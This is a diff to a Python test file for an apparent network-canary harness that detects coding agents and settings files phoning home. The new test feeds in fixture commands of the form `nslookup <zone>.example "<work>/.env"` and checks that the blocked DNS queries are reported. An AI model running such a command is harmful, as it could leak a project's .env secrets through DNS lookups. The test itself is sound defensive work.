@@ -617,7 +617,15 @@ def written_config(tmp: Path, items: list[pack.Item]) -> Path:
     folder = tmp / "kept"
     folder.mkdir()
     return agent._write_column(  # pyright: ignore[reportPrivateUsage]
-        loaded, settings, sha, "settings.json", "01-settings", "toy-agent 1.0", folder, items
+        loaded,
+        settings,
+        sha,
+        "settings.json",
+        "01-settings",
+        "toy-agent 1.0",
+        folder,
+        items,
+        str(loaded.directory),
     )
 
 
@@ -1011,6 +1019,42 @@ def test_a_dns_query_an_attempt_owns_is_not_the_settings_files_phone_home(
     assert phoned == ([] if owned else [f"refused phone-home in s0.json: dns {shown} ({count}x)"])
     # The run's incomplete reasons agree: only an unowned record is one.
     assert ("incomplete" in door.rows["result"][0]) == (not owned)
+
+
+def test_two_dns_names_that_print_alike_are_two_lines_of_refused_phone_home(
+    tmp_path: Path,
+    monkeypatch: pytest.MonkeyPatch,
+    judge: list[str],
+    netns: None,
+) -> None:
+    """docs/canary.md, "The coding-agent check": each direct record of the
+    attempts flow that no attempt owns is a line of refused phone-home with
+    the count its `network:` line gives. Two queries under no attempt's
+    zone whose names hold the planted key both print as `[withheld]`, and
+    stay two lines, as on stderr."""
+    mine = tmp_path / "mine"
+    mine.mkdir()
+    zones = ["a", "b"]
+    for zone in zones:
+        item = dns_item(
+            f"dns-key-{zone}",
+            f"{zone}.zone.example",
+            f'nslookup {zone}.zone.example "{{work}}/.env"',
+            host=f"{zone}.other.example",
+        )
+        (mine / f"{item.id}.toml").write_text(attempt_file(item), encoding="utf-8")
+    door = run_door(
+        tmp_path,
+        monkeypatch,
+        judge,
+        [OPEN],
+        profile_body=toy_profile_text(tmp_path),
+        extra_args=["--pack", str(mine)],
+    )
+    blocked = BLOCKED_DNS.findall(door.result.stderr)
+    assert len(blocked) == len(zones) and len({shown for shown, _ in blocked}) == 1
+    phoned = [x for x in door.result.stdout.splitlines() if x.startswith("refused phone-home")]
+    assert phoned == [f"refused phone-home in s0.json: dns {s} ({n}x)" for s, n in blocked]
 
 
 @pytest.mark.parametrize(
